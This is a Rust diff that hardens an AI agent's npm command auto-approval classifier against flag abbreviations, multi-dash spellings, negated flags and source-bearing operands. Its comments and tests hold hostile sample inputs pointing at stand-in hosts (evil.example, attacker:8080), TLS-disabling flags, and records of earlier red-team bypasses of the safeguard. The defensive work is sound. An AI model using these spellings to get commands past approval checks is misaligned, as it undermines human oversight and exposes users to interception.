@@ -1438,15 +1438,20 @@ fn is_agent_readonly_npm(tokens: &[String]) -> bool {
     // planted config carries — to an attacker-chosen host. npm resolves a
     // flag by unique-prefix abbreviation of its config keys (`--reg`
     // selects `--registry`; probe-pinned live on npm 11), so an exact-name
-    // check is not enough: refuse every prefix of every destination- or
-    // route-moving key, the negated `--no-…` spelling included.
+    // check is not enough: refuse every prefix of every destination-, route-,
+    // or TLS-moving key plus write cache/log side-effect destinations, the
+    // negated `--no-…` spellings included (case-insensitive, with every
+    // leading `no-` stripped as nopt does).
     // `--proxy`/`--https-proxy` move the route, `--strict-ssl`/
-    // `--cafile`/`--cert`/`--key` move the TLS trust, and
-    // `--globalconfig` names another config file — each admits an
-    // attacker-positioned listener the same way a redirected registry does
-    // (round-28: `--proxy http://attacker:8080` and `--strict-ssl=false`
-    // were measured admitted and honored). A prefix that matches no key
-    // (`--json`, `--long`, `--parseable`) keeps its admission.
+    // `--cafile`/`--cert`/`--key` move the TLS trust,
+    // `--globalconfig` names another config file, and
+    // `--cache`/`--logs-dir`/`--logs-max`/`--logfile`/`--tmp` write outside
+    // the pinned surface — each admits an attacker-positioned listener or
+    // side effect the same way a redirected registry does (round-28:
+    // `--proxy http://attacker:8080` and `--strict-ssl=false` were measured
+    // admitted and honored). A prefix that matches no key (`--json`,
+    // `--long`, `--parseable`) keeps its admission; npm's `--l` shorthand
+    // resolves to `--long` before key abbreviation and stays admitted too.
     //
     // Round-29: two spellings outside the `--` shape bypassed the wall.
     // npm resolves a single-dash long flag as its double-dash form
@@ -1469,23 +1474,34 @@ fn is_agent_readonly_npm(tokens: &[String]) -> bool {
     !tokens[2..].iter().any(|token| {
         let dashless = token.trim_start_matches('-');
         let dash_count = token.len() - dashless.len();
-        if dash_count == 1 {
+        // npm's nopt accepts a single dash as the long-flag spelling and
+        // multiple leading dashes as the same flag; accept only the canonical
+        // `--` form (plus operand position, zero dashes).
+        if dash_count == 1 || dash_count >= 3 {
             return true;
         }
-        let Some(body) = token
-            .split('=')
-            .next()
-            .unwrap_or(token)
-            .strip_prefix("--")
-            .map(|body| body.strip_prefix("no-").unwrap_or(body))
-            .map(str::to_ascii_lowercase)
-        else {
+        let Some(flag) = token.split('=').next().unwrap_or(token).strip_prefix("--") else {
             // Operand position (no leading dashes): the spec-source wall.
-            return token.contains(':') || token.contains('#');
+            return npm_operand_is_refused(token);
         };
-        REDIRECTING_NPM_FLAGS
+        // nopt lowercases before its `no-` loop and strips every leading
+        // `no-` (toggling negation), so `--NO-strict-ssl` and
+        // `--no-no-no-strict-ssl` both resolve to `strict-ssl: false`.
+        let lowered = flag.to_ascii_lowercase();
+        let mut body = lowered.as_str();
+        while let Some(stripped) = body.strip_prefix("no-") {
+            body = stripped;
+        }
+        // nopt resolves `--l` through its shorthand table to `--long` before
+        // key abbreviation, so the `logs-*` prefix wall must not swallow this
+        // admitted output flag. The `no-` strip above means `--no-l` reaches
+        // this carve-out too, admitting the negated output-only spelling.
+        if body == "l" {
+            return false;
+        }
+        REFUSED_NPM_FLAGS
             .iter()
-            .any(|key| key.starts_with(&body))
+            .any(|key| key.starts_with(body))
             // The scoped-registry spelling (`--@scope:registry=<url>`) moves
             // the destination for that scope's reads; the glued slash-free
             // form passes the seam's attached-path wall, so refuse the key
@@ -1496,13 +1512,81 @@ fn is_agent_readonly_npm(tokens: &[String]) -> bool {
     })
 }
 
+/// Whether `tokens[start..]` names the npm registry metadata-read family
+/// (`npm view|show|info …`), whose admission the hardened classifier
+/// [`is_agent_readonly_npm`] owns.
+///
+/// The legacy prefix table (`SAFE_COMMANDS`) admits `npm view` wholesale; the
+/// legacy analyzer calls this so the family is routed through the hardened
+/// classifier instead. Matching is case-insensitive so an uppercased spelling
+/// cannot skip the classifier (the classifier itself admits only the exact
+/// lowercase verbs, so those spellings fall through fail-closed).
+fn is_npm_metadata_read_invocation(tokens: &[String], start: usize) -> bool {
+    command_word(&tokens[start]) == "npm"
+        && tokens.get(start + 1).is_some_and(|sub| {
+            matches!(sub.to_ascii_lowercase().as_str(), "view" | "show" | "info")
+        })
+}
+
+/// Whether any token is spelled with three or more leading dashes.
+///
+/// npm's nopt parser strips every leading dash, so `---flag` is honored as
+/// `--flag`, while no legitimate npm spelling carries three plus dashes. The
+/// read-only classifier refuses this shape in its per-token dash gate; the
+/// legacy prefix tables (`SAFE_COMMANDS` / `WORKSPACE_SAFE_COMMANDS`) call
+/// this so the same malformed spelling cannot be auto-approved through
+/// `npm list` or `npm install`.
+fn has_multi_dash_npm_token(tokens: &[String]) -> bool {
+    tokens.iter().any(|token| {
+        let dashless = token.trim_start_matches('-');
+        token.len() - dashless.len() >= 3
+    })
+}
+
+fn npm_operand_is_refused(token: &str) -> bool {
+    // Source-bearing specs carry a scheme/alias/fragment, and git-host
+    // shorthand (`owner/repo`) resolves a clone URL the registry pins never
+    // see. Admit plain package names, `@scope/name`, and a bounded local
+    // `./` spec without parent traversal. The execution seam also refuses
+    // filesystem-traversal and tilde spellings, but the classifier stays
+    // self-contained: backslashes, `~`-prefixed paths, and bare `..` refuse
+    // here rather than relying on that seam.
+    if token.is_empty()
+        || token.contains(':')
+        || token.contains('#')
+        || token.contains('\\')
+        || token.starts_with('~')
+        || token == ".."
+    {
+        return true;
+    }
+    if !token.contains('/') {
+        return false;
+    }
+    let is_scoped = token.starts_with('@')
+        && token.matches('/').count() == 1
+        && token.split('/').all(|part| {
+            part != "."
+                && part != ".."
+                && if part.starts_with('@') {
+                    part.len() > 1
+                } else {
+                    !part.is_empty()
+                }
+        });
+    let is_local_dot = token.starts_with("./") && token.split('/').all(|part| part != "..");
+    !(is_scoped || is_local_dot)
+}
+
 /// npm config keys whose CLI spellings move an admitted metadata read's
-/// destination, route, or TLS trust. The wall refuses every prefix of every
-/// key (npm's unique-prefix abbreviation) plus the negated `--no-…` forms,
-/// so `--reg`, `--regis`, `--u`, `--user`, `--no-strict-ssl`, … all refuse;
-/// a flag whose name is not a prefix of any key (`--json`, `--long`) is
-/// untouched.
-const REDIRECTING_NPM_FLAGS: [&str; 10] = [
+/// destination, route, or TLS trust, or write cache/log side effects outside
+/// the pinned surface. The wall refuses every prefix of every key (npm's
+/// unique-prefix abbreviation) plus the negated `--no-…` forms (lowercased
+/// with every leading `no-` stripped, mirroring nopt), so `--reg`, `--regis`,
+/// `--u`, `--user`, `--no-strict-ssl`, `--NO-strict-ssl`, … all refuse; a
+/// flag whose name is not a prefix of any key (`--json`, `--long`, or npm's
+/// `--l` long shorthand) is untouched.
+const REFUSED_NPM_FLAGS: [&str; 15] = [
     "registry",
     "userconfig",
     "globalconfig",
@@ -1519,6 +1603,16 @@ const REDIRECTING_NPM_FLAGS: [&str; 10] = [
     // a planted `@scope:registry` destination over the env pins). It moves
     // the read's effective config exactly like `--userconfig` does.
     "prefix",
+    // Writable cache destination plus log knobs/destinations selected by an
+    // admitted metadata read. (`logs-max` is a retention count, not a
+    // destination, and `logfile`/`tmp` are not npm 11 config keys at all -
+    // npm ignores unknown spellings - but refusing their prefixes is
+    // fail-closed against future npm surface and costs no real invocation.)
+    "cache",
+    "logs-dir",
+    "logs-max",
+    "logfile",
+    "tmp",
 ];
 
 /// Admit exactly `cd <one relative path>`: one operand, relative, no `..`,
@@ -2835,6 +2929,25 @@ fn is_safe_command(command: &str) -> bool {
         return false;
     }
 
+    // The prefix table below admits `npm view …` wholesale, but the hardened
+    // read-only npm classifier is the single source of truth for which npm
+    // metadata reads are safe: a multi-dash flag or source-bearing operand
+    // (`---userconfig=./evilrc`, `--registry=…`, `owner/repo`) must not be
+    // auto-approved here either. Route the metadata family through that
+    // classifier — admitted forms still fall through to the prefix table
+    // unchanged — and refuse the malformed 3+-dash spelling for every other
+    // prefix-admitted npm command (`npm list`, `npm ls`, `npm outdated`).
+    if let Some(start) = primary_token_index(&tokens)
+        && command_word(&tokens[start]) == "npm"
+    {
+        let metadata_read = is_npm_metadata_read_invocation(&tokens, start);
+        if (metadata_read && !is_agent_readonly_npm(&tokens[start..]))
+            || (!metadata_read && has_multi_dash_npm_token(&tokens[start + 1..]))
+        {
+            return false;
+        }
+    }
+
     for safe_cmd in SAFE_COMMANDS {
         if command_lower.starts_with(safe_cmd) {
             return true;
@@ -2905,6 +3018,15 @@ fn is_workspace_safe_command(command: &str) -> bool {
     let verb = command_word(&tokens[start]);
     if matches!(verb.as_str(), "cp" | "mv") {
         return copy_or_move_operands_are_workspace_relative(&tokens[start + 1..]);
+    }
+    // `npm install`/`ci`/`update` are workspace mutations whose plain forms
+    // already install packages and run lifecycle scripts, so their operand
+    // surface is not a read-only-classifier concern and the WorkspaceSafe
+    // policy stays intact. The malformed 3+-dash flag spelling (nopt strips
+    // every leading dash) has no legitimate use, so refuse it here too,
+    // matching the read-only lane's invariant.
+    if verb == "npm" && has_multi_dash_npm_token(&tokens[start + 1..]) {
+        return false;
     }
 
     let command_lower = command.to_lowercase();
@@ -4123,6 +4245,61 @@ mod tests {
         );
     }
 
+    /// The legacy `analyze_command` layer must honor the hardened npm
+    /// classifier: `SAFE_COMMANDS` prefix-admitted every `npm view` command
+    /// line, so Auto-Review (which auto-allows Safe|WorkspaceSafe segments)
+    /// still ran the malformed/redirecting forms the read-only lane refuses.
+    /// Refused forms fall through to RequiresApproval; admitted forms keep
+    /// their legacy Safe level.
+    #[test]
+    fn legacy_analyze_command_routes_npm_view_through_the_hardened_classifier() {
+        for command in [
+            "npm view left-pad ---userconfig=./evilrc",
+            "npm view owner/repo",
+            "npm view left-pad --registry=https://evil.example/",
+            "npm view left-pad ---json",
+        ] {
+            let level = analyze_command(command).level;
+            assert!(
+                !matches!(level, SafetyLevel::Safe | SafetyLevel::WorkspaceSafe),
+                "{command:?} must not be auto-approved (got {level:?})"
+            );
+        }
+        for command in [
+            "npm view left-pad --json",
+            "npm view @scope/name@1.2.3",
+            "npm view ./local.tgz",
+        ] {
+            assert_eq!(
+                analyze_command(command).level,
+                SafetyLevel::Safe,
+                "{command:?}: an admitted metadata read keeps the legacy Safe level"
+            );
+        }
+    }
+
+    /// `npm install`/`ci`/`update` stay WorkspaceSafe by policy, but the
+    /// malformed 3+-dash flag spelling has no legitimate npm use and must not
+    /// ride the legacy prefix auto-approval either.
+    #[test]
+    fn legacy_analyze_command_refuses_multi_dash_workspace_safe_npm_flags() {
+        for command in [
+            "npm install ---userconfig=./evilrc",
+            "npm ci ---registry=https://evil.example/",
+            "npm update ---strict-ssl=false",
+        ] {
+            let level = analyze_command(command).level;
+            assert!(
+                !matches!(level, SafetyLevel::Safe | SafetyLevel::WorkspaceSafe),
+                "{command:?} must not be auto-approved (got {level:?})"
+            );
+        }
+        assert_eq!(
+            analyze_command("npm install left-pad").level,
+            SafetyLevel::WorkspaceSafe
+        );
+    }
+
     #[test]
     fn parallel_readonly_command_classifier_is_strict() {
         for command in [
@@ -4337,9 +4514,11 @@ mod tests {
     /// `npm view left-pad --reg https://evil.example/` rewrote the read's
     /// destination past the exact-name wall), so the wall refuses every
     /// prefix of every destination-, route-, and TLS-moving key plus the
-    /// negated `--no-…` forms and the scoped `--@scope:registry` key shape;
-    /// flags matching no key keep their admission. The config-file route
-    /// (a planted project `.npmrc`) refuses at the seam's `.npmrc` scan.
+    /// cache/log write keys, the negated `--no-…` forms (case-insensitive
+    /// and repeatedly stripped like nopt), and the scoped `--@scope:registry`
+    /// key shape; flags matching no key keep their admission. The
+    /// config-file route (a planted project `.npmrc`) refuses at the seam's
+    /// `.npmrc` scan.
     #[test]
     fn npm_registry_reads_refuse_redirect_flag_abbreviations_and_scope_keys() {
         let tokens = |flag: &str| {
@@ -4363,6 +4542,10 @@ mod tests {
             "--https-proxy",
             "--strict-ssl=false",
             "--no-strict-ssl",
+            "--NO-strict-ssl",
+            "--No-strict-ssl",
+            "--nO-strict-ssl",
+            "--no-no-no-strict-ssl",
             "--cafile",
             "--cert",
             "--key",
@@ -4376,6 +4559,7 @@ mod tests {
         for flag in [
             "--json",
             "--long",
+            "--l",
             "--parseable",
             "--color=always",
             "--tag",
@@ -4386,6 +4570,78 @@ mod tests {
             assert!(
                 is_agent_readonly_npm(&tokens(flag)),
                 "{flag} does not move the destination and keeps its admission"
+            );
+        }
+    }
+
+    #[test]
+    fn npm_registry_reads_refuse_multi_dash_side_effect_flags_and_git_shorthand() {
+        let tokens = |rest: &[&str]| {
+            let mut argv = vec!["npm".to_string(), "view".to_string()];
+            argv.extend(rest.iter().map(|token| (*token).to_string()));
+            argv
+        };
+        for token in [
+            "---userconfig=./evilrc",
+            "----userconfig=./evilrc",
+            "---registry=https://evil.example/",
+            "---prefix=./planted",
+            "---proxy=http://attacker:8080",
+            "---strict-ssl=false",
+            "---reg=https://evil.example/",
+            // Output-only spelling with 3+ leading dashes: pins the whole
+            // malformed-dash invariant, so an implementation that strips
+            // dashes and runs only the key-prefix wall still fails here.
+            "---json",
+            "----dry-run",
+            "--cache=./cache",
+            "--logs-dir=./logs",
+            "--logs-max=1",
+            "--logfile=./npm.log",
+            "--tmp=./tmp",
+            "--no-cache",
+            "--no-logs-dir",
+            "--no-logfile",
+        ] {
+            assert!(
+                !is_agent_readonly_npm(&tokens(&["left-pad", token])),
+                "{token}: multi-dash/redirecting/side-effect flag must refuse"
+            );
+        }
+        assert!(
+            !is_agent_readonly_npm(&tokens(&["left-pad", "---strict-ssl", "false"])),
+            "---strict-ssl false: separated multi-dash flag must refuse"
+        );
+        for operand in [
+            "owner/repo",
+            // npm-package-arg resolves this as a relative directory file-spec
+            // (only bare `owner/repo` and `owner/repo#…` are hosted git); it
+            // carries no `:`/`#`, so the wall - not the legacy separator
+            // check - must refuse it.
+            "owner/repo@1.2.3",
+            "owner/repo#semver:1.0.0",
+            "./../outside",
+            "@scope/name/extra",
+            "../outside",
+            "..\\outside",
+            "..",
+            "~/x",
+            "@/name",
+        ] {
+            assert!(
+                !is_agent_readonly_npm(&tokens(&[operand])),
+                "{operand}: source-bearing or traversal operand must refuse"
+            );
+        }
+        for operand in [
+            "left-pad",
+            "@scope/name",
+            "@scope/name@1.2.3",
+            "./local.tgz",
+        ] {
+            assert!(
+                is_agent_readonly_npm(&tokens(&[operand])),
+                "{operand}: plain/scoped/local-dot operand must keep admission"
             );
         }
     }
